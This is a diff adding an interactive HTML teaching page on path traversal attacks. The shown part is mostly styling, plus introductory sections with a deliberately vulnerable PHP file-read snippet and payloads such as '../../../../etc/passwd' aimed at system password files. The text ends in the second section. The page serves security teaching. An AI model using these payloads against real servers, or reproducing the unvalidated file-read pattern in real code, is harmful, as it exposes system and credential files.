@@ -1,0 +1,2055 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PathEscape — Interactive Path Traversal Learning Lab</title>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;700&family=Syne:wght@400;700;800&family=DM+Sans:wght@300;400;500&display=swap" rel="stylesheet">
+<style>
+:root {
+  --bg: #020810;
+  --panel: #06101e;
+  --card: #081528;
+  --border: #0e2240;
+  --accent: #00d4ff;
+  --accent2: #ff4060;
+  --accent3: #00ff88;
+  --accent4: #ffaa00;
+  --accent5: #bf5fff;
+  --text: #b8cce0;
+  --dim: #3a5878;
+  --glow: 0 0 24px rgba(0,212,255,0.35);
+  --glow2: 0 0 24px rgba(255,64,96,0.35);
+  --glow3: 0 0 24px rgba(0,255,136,0.35);
+}
+
+* { margin:0; padding:0; box-sizing:border-box; }
+
+body {
+  background: var(--bg);
+  color: var(--text);
+  font-family: 'DM Sans', sans-serif;
+  font-size: 15px;
+  display: flex;
+  height: 100vh;
+  overflow: hidden;
+}
+
+/* GRID BG */
+body::after {
+  content:'';
+  position:fixed;
+  inset:0;
+  background-image: linear-gradient(rgba(0,212,255,0.03) 1px, transparent 1px),
+                    linear-gradient(90deg, rgba(0,212,255,0.03) 1px, transparent 1px);
+  background-size: 40px 40px;
+  pointer-events:none;
+  z-index:0;
+}
+
+/* SIDEBAR */
+#sidebar {
+  width: 250px;
+  min-width: 250px;
+  background: var(--panel);
+  border-right: 1px solid var(--border);
+  display: flex;
+  flex-direction: column;
+  overflow-y: auto;
+  z-index: 10;
+  position: relative;
+}
+
+.logo {
+  padding: 22px 18px 16px;
+  border-bottom: 1px solid var(--border);
+}
+
+.logo h1 {
+  font-family: 'Syne', sans-serif;
+  font-size: 20px;
+  font-weight: 800;
+  color: var(--accent);
+  text-shadow: var(--glow);
+  letter-spacing: -0.5px;
+}
+
+.logo-sub {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  color: var(--dim);
+  margin-top: 4px;
+}
+
+.progress-wrap { padding: 12px 18px; border-bottom: 1px solid var(--border); }
+.progress-bar { height: 3px; background: var(--border); border-radius: 2px; margin-bottom: 6px; }
+.progress-fill { height: 100%; background: linear-gradient(90deg, var(--accent), var(--accent3)); border-radius: 2px; transition: width 0.5s; width: 0%; }
+.progress-txt { font-family: 'JetBrains Mono', monospace; font-size: 10px; color: var(--dim); }
+
+nav { flex:1; padding: 8px 0; overflow-y: auto; }
+
+.nav-group {
+  padding: 8px 18px 4px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 9px;
+  letter-spacing: 3px;
+  color: var(--dim);
+  text-transform: uppercase;
+}
+
+.nav-item {
+  display: flex;
+  align-items: center;
+  gap: 10px;
+  padding: 8px 18px;
+  cursor: pointer;
+  transition: all 0.2s;
+  border-left: 3px solid transparent;
+  font-size: 13px;
+  font-weight: 500;
+  color: var(--dim);
+  line-height: 1.3;
+}
+
+.nav-item:hover { color: var(--text); background: rgba(0,212,255,0.04); }
+.nav-item.active { color: var(--accent); border-left-color: var(--accent); background: rgba(0,212,255,0.07); }
+.nav-item.done { color: var(--accent3); border-left-color: rgba(0,255,136,0.3); }
+
+.nav-num {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  color: var(--dim);
+  min-width: 18px;
+}
+.nav-item.active .nav-num { color: var(--accent); }
+.nav-item.done .nav-num { color: var(--accent3); }
+.nav-chk { margin-left: auto; color: var(--accent3); font-size: 11px; }
+
+/* BADGE */
+.nbadge {
+  font-size: 9px;
+  padding: 1px 6px;
+  border-radius: 8px;
+  font-family: 'JetBrains Mono', monospace;
+  margin-left: auto;
+}
+.nbadge-lab { background: rgba(255,170,0,0.15); color: var(--accent4); border: 1px solid rgba(255,170,0,0.25); }
+
+/* MAIN */
+#main { flex:1; overflow-y: auto; z-index: 1; position: relative; }
+
+.section { display:none; min-height:100vh; padding:40px; animation: fadeUp 0.35s ease; }
+.section.active { display:block; }
+@keyframes fadeUp { from { opacity:0; transform:translateY(10px); } to { opacity:1; transform:none; } }
+
+/* HEADERS */
+.sec-tag {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  color: var(--accent2);
+  letter-spacing: 4px;
+  text-transform: uppercase;
+  margin-bottom: 8px;
+}
+
+.sec-title {
+  font-family: 'Syne', sans-serif;
+  font-size: 32px;
+  font-weight: 800;
+  color: #fff;
+  line-height: 1.15;
+  margin-bottom: 6px;
+}
+
+.sec-sub {
+  font-size: 14px;
+  color: var(--dim);
+  margin-bottom: 32px;
+  font-weight: 300;
+  font-family: 'JetBrains Mono', monospace;
+}
+
+/* CARDS */
+.card {
+  background: var(--card);
+  border: 1px solid var(--border);
+  border-radius: 10px;
+  padding: 24px;
+  margin-bottom: 20px;
+  position: relative;
+  overflow: hidden;
+}
+
+.card::before {
+  content:'';
+  position: absolute;
+  top:0; left:0; right:0;
+  height: 2px;
+  background: linear-gradient(90deg, var(--accent), transparent);
+}
+.card-r::before { background: linear-gradient(90deg, var(--accent2), transparent); }
+.card-g::before { background: linear-gradient(90deg, var(--accent3), transparent); }
+.card-y::before { background: linear-gradient(90deg, var(--accent4), transparent); }
+.card-p::before { background: linear-gradient(90deg, var(--accent5), transparent); }
+
+.card h3 {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 12px;
+  letter-spacing: 2px;
+  color: var(--accent);
+  margin-bottom: 16px;
+  text-transform: uppercase;
+}
+.card-r h3 { color: var(--accent2); }
+.card-g h3 { color: var(--accent3); }
+.card-y h3 { color: var(--accent4); }
+.card-p h3 { color: var(--accent5); }
+
+.grid2 { display:grid; grid-template-columns:1fr 1fr; gap:20px; }
+.grid3 { display:grid; grid-template-columns:1fr 1fr 1fr; gap:16px; }
+
+/* FOLDER TREE */
+.folder-tree {
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 13px;
+  line-height: 2;
+  background: #010710;
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  padding: 16px 20px;
+  position: relative;
+}
+
+.tree-line { display: flex; align-items: center; gap: 8px; padding: 2px 0; cursor: pointer; transition: all 0.2s; border-radius: 4px; }
+.tree-line:hover { background: rgba(0,212,255,0.05); padding-left: 6px; }
+.tree-line.hl { background: rgba(255,64,96,0.1); color: var(--accent2); }
+.tree-line.hl-g { background: rgba(0,255,136,0.08); color: var(--accent3); }
+.tree-indent { margin-left: 20px; }
+.tree-indent2 { margin-left: 40px; }
+
+.t-dir { color: var(--accent4); }
+.t-file { color: var(--text); }
+.t-sys { color: var(--accent2); }
+.t-link { color: var(--dim); font-size: 11px; }
+
+/* PATH DISPLAY */
+.path-display {
+  background: #010710;
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  padding: 12px 16px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 13px;
+  display: flex;
+  align-items: center;
+  gap: 0;
+  flex-wrap: wrap;
+  gap: 2px;
+  margin: 12px 0;
+}
+
+.path-seg {
+  padding: 2px 6px;
+  border-radius: 3px;
+  transition: all 0.3s;
+}
+
+.path-seg.normal { color: var(--text); }
+.path-seg.slash { color: var(--dim); }
+.path-seg.traversal { color: var(--accent2); background: rgba(255,64,96,0.1); border: 1px solid rgba(255,64,96,0.2); animation: blink 0.5s ease; }
+.path-seg.target { color: var(--accent3); background: rgba(0,255,136,0.08); border: 1px solid rgba(0,255,136,0.2); }
+
+@keyframes blink { 0%,100% { opacity:1; } 50% { opacity:0.3; } }
+
+/* CODE */
+.code {
+  background: #010710;
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  padding: 16px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 12px;
+  line-height: 1.8;
+  overflow-x: auto;
+  margin: 12px 0;
+}
+
+.kw { color: var(--accent5); }
+.fn { color: var(--accent); }
+.str { color: var(--accent3); }
+.cmt { color: var(--dim); font-style: italic; }
+.var { color: var(--accent4); }
+.bad { color: var(--accent2); background: rgba(255,64,96,0.08); }
+
+/* HIGHLIGHT BOXES */
+.hl-box {
+  border-radius: 6px;
+  padding: 14px 18px;
+  margin: 12px 0;
+  font-size: 14px;
+  line-height: 1.6;
+}
+.hl-cyan { background: rgba(0,212,255,0.06); border: 1px solid rgba(0,212,255,0.2); }
+.hl-red { background: rgba(255,64,96,0.06); border: 1px solid rgba(255,64,96,0.2); }
+.hl-green { background: rgba(0,255,136,0.06); border: 1px solid rgba(0,255,136,0.2); }
+.hl-yellow { background: rgba(255,170,0,0.06); border: 1px solid rgba(255,170,0,0.2); }
+.hl-purple { background: rgba(191,95,255,0.06); border: 1px solid rgba(191,95,255,0.2); }
+
+/* STEP LIST */
+.steps { list-style: none; }
+.steps li {
+  display: flex;
+  gap: 14px;
+  padding: 12px 0;
+  border-bottom: 1px solid var(--border);
+  font-size: 13px;
+  line-height: 1.6;
+  align-items: flex-start;
+}
+.steps li:last-child { border: none; }
+.snum {
+  background: var(--accent);
+  color: var(--bg);
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 11px;
+  font-weight: 700;
+  width: 24px;
+  height: 24px;
+  border-radius: 50%;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  flex-shrink: 0;
+  margin-top: 1px;
+}
+.snum-r { background: var(--accent2); color: #fff; }
+.snum-g { background: var(--accent3); color: var(--bg); }
+.snum-y { background: var(--accent4); color: var(--bg); }
+
+/* BTN */
+.btn {
+  display: inline-flex;
+  align-items: center;
+  gap: 8px;
+  padding: 9px 18px;
+  border: 1px solid var(--accent);
+  color: var(--accent);
+  background: rgba(0,212,255,0.07);
+  border-radius: 5px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 11px;
+  cursor: pointer;
+  transition: all 0.2s;
+  letter-spacing: 1px;
+}
+.btn:hover { background: rgba(0,212,255,0.18); box-shadow: var(--glow); }
+.btn-r { border-color: var(--accent2); color: var(--accent2); background: rgba(255,64,96,0.07); }
+.btn-r:hover { background: rgba(255,64,96,0.18); box-shadow: var(--glow2); }
+.btn-g { border-color: var(--accent3); color: var(--accent3); background: rgba(0,255,136,0.07); }
+.btn-g:hover { background: rgba(0,255,136,0.18); box-shadow: var(--glow3); }
+.btn-y { border-color: var(--accent4); color: var(--accent4); background: rgba(255,170,0,0.07); }
+
+/* TOGGLE */
+.tgl-wrap { display:flex; align-items:center; gap:10px; }
+.tgl {
+  width: 44px; height: 22px;
+  background: var(--border); border-radius: 11px;
+  cursor: pointer; position: relative; transition: background 0.3s;
+}
+.tgl.on { background: var(--accent3); }
+.tgl::after {
+  content:''; position:absolute; top:3px; left:3px;
+  width:16px; height:16px; border-radius:50%;
+  background:#fff; transition: left 0.3s;
+}
+.tgl.on::after { left:25px; }
+.tgl-lbl { font-family:'JetBrains Mono',monospace; font-size:11px; color:var(--dim); }
+
+/* FOLDER VIS */
+.folder-vis {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+  padding: 16px;
+  background: #010710;
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  margin: 12px 0;
+  flex-wrap: wrap;
+}
+
+.fnode {
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  gap: 4px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 11px;
+  padding: 10px 12px;
+  border-radius: 6px;
+  border: 1px solid var(--border);
+  background: var(--card);
+  transition: all 0.3s;
+  min-width: 80px;
+  text-align: center;
+}
+
+.fnode.active-dir { border-color: var(--accent); color: var(--accent); background: rgba(0,212,255,0.08); box-shadow: var(--glow); }
+.fnode.escape { border-color: var(--accent2); color: var(--accent2); background: rgba(255,64,96,0.08); }
+.fnode.target-file { border-color: var(--accent3); color: var(--accent3); background: rgba(0,255,136,0.08); }
+
+.f-arrow { color: var(--dim); font-size: 16px; }
+
+/* PAYLOAD TESTER */
+#payload-input {
+  width: 100%;
+  background: #010710;
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  color: var(--accent3);
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 14px;
+  padding: 12px 16px;
+  outline: none;
+  transition: border-color 0.2s;
+}
+#payload-input:focus { border-color: var(--accent); }
+
+#payload-result {
+  margin-top: 14px;
+  padding: 16px;
+  border-radius: 8px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 12px;
+  line-height: 1.8;
+  min-height: 80px;
+  border: 1px solid var(--border);
+  background: #010710;
+  transition: all 0.3s;
+}
+
+/* SLIDER */
+input[type=range] {
+  width: 100%;
+  accent-color: var(--accent);
+  cursor: pointer;
+  margin: 8px 0;
+}
+
+/* TABLE */
+.cmp-table { width:100%; border-collapse:collapse; margin:12px 0; }
+.cmp-table th, .cmp-table td {
+  padding: 10px 14px;
+  border: 1px solid var(--border);
+  font-size: 13px;
+  text-align: left;
+}
+.cmp-table th {
+  background: var(--border);
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  letter-spacing: 2px;
+  color: var(--accent);
+}
+.cmp-table tr:nth-child(even) td { background: rgba(255,255,255,0.01); }
+.y { color: var(--accent3); font-weight:700; }
+.n { color: var(--accent2); font-weight:700; }
+.m { color: var(--accent4); font-weight:700; }
+
+/* LAB STEPPER */
+.lab-flow { display:flex; flex-direction:column; gap:0; }
+
+.lab-step {
+  display: flex;
+  gap: 16px;
+  position: relative;
+}
+
+.lab-step:not(:last-child)::after {
+  content:'';
+  position: absolute;
+  left: 15px; top: 34px; bottom: 0;
+  width: 2px;
+  background: var(--border);
+}
+.lab-step.done::after { background: var(--accent3); }
+
+.ldot {
+  width: 32px; height: 32px; border-radius: 50%;
+  border: 2px solid var(--border);
+  display: flex; align-items: center; justify-content: center;
+  font-family: 'JetBrains Mono', monospace; font-size: 11px;
+  background: var(--panel); flex-shrink: 0;
+  z-index: 1; margin-top: 4px;
+  cursor: pointer; transition: all 0.3s;
+}
+.ldot:hover { border-color: var(--accent); color: var(--accent); }
+.lab-step.done .ldot { border-color: var(--accent3); color: var(--accent3); background: rgba(0,255,136,0.08); }
+.lab-step.active-step .ldot { border-color: var(--accent); color: var(--accent); background: rgba(0,212,255,0.1); box-shadow: var(--glow); }
+
+.lcontent { padding: 4px 0 28px; flex:1; }
+.lcontent h4 { font-family: 'JetBrains Mono', monospace; font-size: 12px; color: var(--text); margin-bottom: 6px; }
+.lab-step.active-step .lcontent h4 { color: var(--accent); }
+.lab-step.done .lcontent h4 { color: var(--accent3); }
+.lcontent p { font-size: 13px; color: var(--dim); line-height: 1.6; }
+
+.why-badge {
+  display: inline-block;
+  background: rgba(0,212,255,0.07);
+  border: 1px solid rgba(0,212,255,0.2);
+  border-left: 2px solid var(--accent);
+  padding: 7px 12px;
+  margin-top: 8px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 11px;
+  color: var(--accent);
+  border-radius: 0 5px 5px 0;
+  display: block;
+}
+
+/* ENCODING VIS */
+.encode-flow {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+  flex-wrap: wrap;
+  margin: 16px 0;
+}
+
+.encode-box {
+  background: var(--card);
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  padding: 10px 14px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 12px;
+  text-align: center;
+  min-width: 100px;
+}
+
+.encode-box.input { border-color: var(--accent2); color: var(--accent2); }
+.encode-box.step1 { border-color: var(--accent4); color: var(--accent4); }
+.encode-box.step2 { border-color: var(--accent3); color: var(--accent3); }
+.encode-arrow { color: var(--dim); font-size: 18px; }
+
+/* FILE PREVIEW */
+.file-preview {
+  background: #010710;
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  overflow: hidden;
+  margin: 12px 0;
+}
+
+.file-preview-header {
+  padding: 8px 14px;
+  background: var(--border);
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 11px;
+  color: var(--accent);
+  display: flex;
+  align-items: center;
+  gap: 8px;
+}
+
+.file-preview-body {
+  padding: 14px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 12px;
+  line-height: 1.8;
+  color: var(--accent3);
+  max-height: 180px;
+  overflow-y: auto;
+}
+
+/* IMPACT CARD */
+.impact-item {
+  background: var(--card);
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  padding: 20px;
+}
+.impact-icon { font-size: 28px; margin-bottom: 8px; }
+.impact-title { font-family: 'Syne', sans-serif; font-weight: 700; font-size: 15px; color: var(--accent2); margin-bottom: 6px; }
+.impact-desc { font-size: 13px; color: var(--dim); line-height: 1.5; }
+.sev-tag {
+  display: inline-block;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 10px;
+  padding: 2px 8px;
+  border-radius: 10px;
+  margin-top: 8px;
+}
+.sev-c { background: rgba(255,64,96,0.15); color: var(--accent2); border: 1px solid rgba(255,64,96,0.3); }
+.sev-h { background: rgba(255,170,0,0.15); color: var(--accent4); border: 1px solid rgba(255,170,0,0.3); }
+
+/* DEFENSE TOGGLE */
+.def-row {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+  padding: 12px 14px;
+  background: var(--card);
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  margin: 8px 0;
+  transition: all 0.4s;
+}
+.def-row.protected { background: rgba(0,255,136,0.05); border-color: rgba(0,255,136,0.2); }
+.def-label { flex:1; font-family: 'JetBrains Mono', monospace; font-size: 12px; }
+.def-status { font-family: 'JetBrains Mono', monospace; font-size: 11px; }
+.def-status.ok { color: var(--accent3); }
+.def-status.bad { color: var(--accent2); }
+
+/* MINDSET */
+.mindset-q {
+  background: rgba(255,170,0,0.05);
+  border: 2px solid rgba(255,170,0,0.25);
+  border-radius: 10px;
+  padding: 28px;
+  text-align: center;
+  margin: 20px 0;
+}
+.mindset-q .q-sym { font-size: 56px; color: var(--accent4); font-family: 'Syne', sans-serif; font-weight: 800; line-height: 1; text-shadow: 0 0 30px var(--accent4); }
+.mindset-q h3 { font-family: 'Syne', sans-serif; font-size: 18px; color: #fff; margin: 14px 0 8px; line-height: 1.4; }
+.mindset-q p { font-size: 13px; color: var(--dim); }
+
+/* DECISION FLOW */
+.dec-flow { display: flex; flex-direction: column; gap: 8px; margin: 16px 0; }
+.dec-item {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+  padding: 10px 14px;
+  border-radius: 6px;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 12px;
+  border: 1px solid var(--border);
+  background: var(--card);
+}
+.dec-item.yes { border-color: rgba(0,255,136,0.3); background: rgba(0,255,136,0.05); }
+.dec-item.no { border-color: rgba(255,64,96,0.3); background: rgba(255,64,96,0.05); }
+.dec-q { color: var(--accent4); flex:1; }
+.dec-ans { font-weight: 700; }
+.dec-ans.yes { color: var(--accent3); }
+.dec-ans.no { color: var(--accent2); }
+
+/* NAV BOTTOM */
+.sec-nav { display:flex; justify-content:space-between; margin-top:40px; padding-top:24px; border-top:1px solid var(--border); }
+
+/* SCROLL */
+::-webkit-scrollbar { width:5px; }
+::-webkit-scrollbar-track { background:var(--panel); }
+::-webkit-scrollbar-thumb { background:var(--border); border-radius:3px; }
+::-webkit-scrollbar-thumb:hover { background:var(--accent); }
+
+/* TOOLTIP */
+[data-tip] { position:relative; cursor:help; border-bottom:1px dotted var(--dim); }
+[data-tip]:hover::after {
+  content:attr(data-tip);
+  position:absolute; bottom:110%; left:50%; transform:translateX(-50%);
+  background:var(--card); border:1px solid var(--accent);
+  color:var(--accent); padding:5px 10px; border-radius:4px;
+  font-size:11px; font-family:'JetBrains Mono',monospace;
+  white-space:nowrap; z-index:100; box-shadow:var(--glow);
+}
+
+/* NULL BYTE VIS */
+.null-vis {
+  display: flex;
+  align-items: stretch;
+  gap: 0;
+  margin: 16px 0;
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  overflow: hidden;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 12px;
+}
+.null-part {
+  padding: 12px 16px;
+  display: flex;
+  flex-direction: column;
+  gap: 4px;
+}
+.null-part.traversal { background: rgba(255,64,96,0.08); border-right: 1px solid var(--border); flex:2; }
+.null-part.null-byte { background: rgba(191,95,255,0.12); border-right: 1px solid var(--border); flex:1; text-align:center; }
+.null-part.ext { background: rgba(0,212,255,0.06); flex:1; }
+.null-part-lbl { font-size:10px; color:var(--dim); text-transform:uppercase; letter-spacing:1px; margin-bottom:4px; }
+.null-part-val { font-size:14px; }
+.null-part.traversal .null-part-val { color: var(--accent2); }
+.null-part.null-byte .null-part-val { color: var(--accent5); }
+.null-part.ext .null-part-val { color: var(--accent); }
+
+/* ANIMATED PATH */
+@keyframes pathSlide {
+  0% { transform: translateX(-10px); opacity:0; }
+  100% { transform: translateX(0); opacity:1; }
+}
+.path-anim { animation: pathSlide 0.4s ease forwards; }
+
+/* BIG STAT */
+.big-stat {
+  text-align: center;
+  padding: 20px;
+}
+.stat-num {
+  font-family: 'Syne', sans-serif;
+  font-size: 48px;
+  font-weight: 800;
+  color: var(--accent);
+  text-shadow: var(--glow);
+  line-height: 1;
+}
+.stat-label { font-family: 'JetBrains Mono', monospace; font-size: 11px; color: var(--dim); margin-top: 6px; }
+
+/* TARGET FILES */
+.target-file-btn {
+  display: flex;
+  align-items: center;
+  gap: 12px;
+  padding: 10px 14px;
+  background: var(--card);
+  border: 1px solid var(--border);
+  border-radius: 6px;
+  cursor: pointer;
+  transition: all 0.2s;
+  font-family: 'JetBrains Mono', monospace;
+  font-size: 12px;
+  margin: 6px 0;
+}
+.target-file-btn:hover { border-color: var(--accent2); color: var(--accent2); background: rgba(255,64,96,0.06); }
+.target-file-btn.active { border-color: var(--accent3); color: var(--accent3); background: rgba(0,255,136,0.06); }
+.tf-os { font-size:10px; color:var(--dim); margin-left:auto; }
+
+@media (max-width: 880px) {
+  body { flex-direction:column; }
+  #sidebar { width:100%; min-width:100%; height:auto; flex-direction:row; overflow-x:auto; }
+  .logo { display:none; }
+  nav { display:flex; flex-direction:row; overflow-x:auto; white-space:nowrap; }
+  .nav-group { display:none; }
+  .nav-item { white-space:nowrap; border-left:none; border-bottom:3px solid transparent; }
+  .nav-item.active { border-bottom-color:var(--accent); border-left:none; }
+  .grid2,.grid3 { grid-template-columns:1fr; }
+  .section { padding:20px; }
+  .null-vis { flex-direction:column; }
+}
+</style>
+</head>
+<body>
+
+<!-- SIDEBAR -->
+<div id="sidebar">
+  <div class="logo">
+    <h1>PathEscape</h1>
+    <div class="logo-sub">// path traversal learning lab</div>
+  </div>
+  <div class="progress-wrap">
+    <div class="progress-bar"><div class="progress-fill" id="pf"></div></div>
+    <div class="progress-txt" id="ptxt">0 / 15 visited</div>
+  </div>
+  <nav id="nav">
+    <div class="nav-group">Core Concepts</div>
+    <div class="nav-item active" onclick="goTo(0)"><span class="nav-num">01</span>Core Concept</div>
+    <div class="nav-item" onclick="goTo(1)"><span class="nav-num">02</span>How It Works</div>
+    <div class="nav-item" onclick="goTo(2)"><span class="nav-num">03</span>Understanding ../</div>
+    <div class="nav-item" onclick="goTo(3)"><span class="nav-num">04</span>Attacker Mindset</div>
+    <div class="nav-item" onclick="goTo(4)"><span class="nav-num">05</span>Target Files</div>
+    <div class="nav-item" onclick="goTo(5)"><span class="nav-num">06</span>PT vs LFI vs RFI</div>
+    <div class="nav-item" onclick="goTo(6)"><span class="nav-num">07</span>Core Simulation</div>
+    <div class="nav-group">PortSwigger Labs</div>
+    <div class="nav-item" onclick="goTo(7)"><span class="nav-num">08</span>Lab 1: Basic <span class="nbadge nbadge-lab">LAB</span></div>
+    <div class="nav-item" onclick="goTo(8)"><span class="nav-num">09</span>Lab 2: Absolute Path <span class="nbadge nbadge-lab">LAB</span></div>
+    <div class="nav-item" onclick="goTo(9)"><span class="nav-num">10</span>Lab 3: Double Encoding <span class="nbadge nbadge-lab">LAB</span></div>
+    <div class="nav-item" onclick="goTo(10)"><span class="nav-num">11</span>Lab 4: Start of Path <span class="nbadge nbadge-lab">LAB</span></div>
+    <div class="nav-item" onclick="goTo(11)"><span class="nav-num">12</span>Lab 5: Null Byte <span class="nbadge nbadge-lab">LAB</span></div>
+    <div class="nav-group">Advanced</div>
+    <div class="nav-item" onclick="goTo(12)"><span class="nav-num">13</span>Why Defenses Fail</div>
+    <div class="nav-item" onclick="goTo(13)"><span class="nav-num">14</span>Defense & Mitigation</div>
+    <div class="nav-item" onclick="goTo(14)"><span class="nav-num">15</span>Real-World Impact</div>
+  </nav>
+</div>
+
+<!-- MAIN -->
+<div id="main">
+
+<!-- ── SEC 1: CORE CONCEPT ── -->
+<div class="section active" id="sec-0">
+  <div class="sec-tag">// SECTION 01</div>
+  <div class="sec-title">What Is Path Traversal?</div>
+  <div class="sec-sub">$ escape the folder → access the system</div>
+
+  <div class="grid2">
+    <div class="card card-r">
+      <h3>🎯 The Attack</h3>
+      <div class="hl-red" style="font-size:15px; line-height:1.8; text-align:center;">
+        App expects: <code style="color:var(--accent3)">/images/dog.jpg</code><br>
+        Attacker sends: <code style="color:var(--accent2)">../../../../etc/passwd</code><br><br>
+        <strong style="color:var(--accent2)">Result: Password file exposed.</strong>
+      </div>
+    </div>
+    <div class="card">
+      <h3>🏨 Real-World Analogy</h3>
+      <div class="hl-yellow" style="font-size:13px; line-height:1.8;">
+        You're given access to <strong style="color:var(--accent4)">Room 101</strong>.<br>
+        But you discover a corridor:<br>
+        Room 101 → Back → Back → <strong style="color:var(--accent2)">Server Room</strong><br><br>
+        The app gives access to <code>/images/</code> —<br>
+        but <code>../</code> is the hidden corridor.
+      </div>
+    </div>
+  </div>
+
+  <div class="card">
+    <h3>🗂 INTERACTIVE FOLDER TREE — Click a file</h3>
+    <div class="grid2">
+      <div class="folder-tree">
+        <div class="tree-line t-dir">📁 / (root)</div>
+        <div class="tree-indent">
+          <div class="tree-line t-dir">📁 var/</div>
+          <div class="tree-indent">
+            <div class="tree-line t-dir">📁 www/</div>
+            <div class="tree-indent">
+              <div class="tree-line t-dir">📁 html/</div>
+              <div class="tree-indent">
+                <div class="tree-line t-file" onclick="previewFile('images')">📁 images/ ← <span style="color:var(--accent)">allowed zone</span></div>
+                <div class="tree-indent">
+                  <div class="tree-line t-file" onclick="previewFile('dog')">🖼 dog.jpg</div>
+                  <div class="tree-line t-file" onclick="previewFile('cat')">🖼 cat.jpg</div>
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div class="tree-indent">
+          <div class="tree-line t-dir">📁 etc/</div>
+          <div class="tree-indent">
+            <div class="tree-line t-sys" onclick="previewFile('passwd')">🔴 passwd ← attacker target</div>
+            <div class="tree-line t-sys" onclick="previewFile('shadow')">🔴 shadow</div>
+          </div>
+        </div>
+      </div>
+      <div id="file-preview-panel">
+        <div class="file-preview">
+          <div class="file-preview-header">📄 Click a file in the tree to preview</div>
+          <div class="file-preview-body" id="file-content" style="color:var(--dim);">// select a file...</div>
+        </div>
+        <div id="file-status" style="margin-top:10px; font-family:'JetBrains Mono',monospace; font-size:12px; color:var(--dim);">Waiting for selection...</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="card card-r">
+    <h3>💻 Vulnerable Server Code</h3>
+    <div class="code">
+<span class="cmt">// Developer's code (vulnerable)</span><br>
+<span class="var">$file</span> = <span class="fn">$_GET</span>[<span class="str">'filename'</span>];<br>
+<span class="fn">readfile</span>(<span class="str">"/var/www/images/"</span> . <span class="var">$file</span>); <span class="bad">// NO VALIDATION</span><br><br>
+<span class="cmt">// Developer expects: filename=dog.jpg</span><br>
+<span class="cmt">// Attacker sends:    filename=../../../../etc/passwd</span>
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <div></div>
+    <button class="btn" onclick="nextSec()">Next: How It Works →</button>
+  </div>
+</div>
+
+<!-- ── SEC 2: HOW IT WORKS ── -->
+<div class="section" id="sec-1">
+  <div class="sec-tag">// SECTION 02</div>
+  <div class="sec-title">How It Works</div>
+  <div class="sec-sub">$ user_input → path_concat → server → sensitive_file</div>
+
+  <div class="card">
+    <h3>⚡ ATTACK FLOW — Click Each Stage</h3>
+    <div style="display:flex; gap:8px; flex-wrap:wrap; margin-bottom:16px;">
+      <button class="btn" onclick="showFlow(0)">① User Input</button>
+      <button class="btn" onclick="showFlow(1)">② Path Built</button>
+      <button class="btn" onclick="showFlow(2)">③ ../ Traversal</button>
+      <button class="btn" onclick="showFlow(3)">④ Server Reads</button>
+      <button class="btn btn-r" onclick="showFlow(4)">⑤ File Exposed</button>
+    </div>
+    <div id="flow-path" class="path-display">
+      <span style="color:var(--dim); font-family:'JetBrains Mono',monospace; font-size:12px;">▷ Click a stage above</span>
+    </div>
+    <div id="flow-explain" class="hl-cyan" style="font-size:13px; font-family:'JetBrains Mono',monospace; min-height:50px; display:flex; align-items:center;">
+      ▷ Click a stage to see what happens at each step
+    </div>
+  </div>
+
+  <div class="grid2">
+    <div class="card">
+      <h3>🔗 PATH CONCATENATION</h3>
+      <div class="hl-yellow" style="font-size:13px; line-height:1.8;">
+        <strong style="color:var(--accent4)">Base path</strong> (hardcoded): <code>/var/www/images/</code><br>
+        <strong style="color:var(--accent2)">User input</strong> (attacker): <code>../../../etc/passwd</code><br>
+        <strong style="color:var(--accent3)">Combined</strong>: <code>/var/www/images/../../../etc/passwd</code><br><br>
+        After OS resolves: <code style="color:var(--accent2)">/etc/passwd</code>
+      </div>
+    </div>
+    <div class="card card-r">
+      <h3>🚨 Entry Points</h3>
+      <ul class="steps">
+        <li><span class="snum snum-r">!</span><div><strong>Image viewers</strong> — <code>?img=photo.jpg</code></div></li>
+        <li><span class="snum snum-r">!</span><div><strong>File downloads</strong> — <code>?file=report.pdf</code></div></li>
+        <li><span class="snum snum-r">!</span><div><strong>Log viewers</strong> — <code>?log=access.log</code></div></li>
+        <li><span class="snum snum-r">!</span><div><strong>Template loading</strong> — <code>?page=home</code></div></li>
+      </ul>
+    </div>
+  </div>
+
+  <div class="sec-nav">
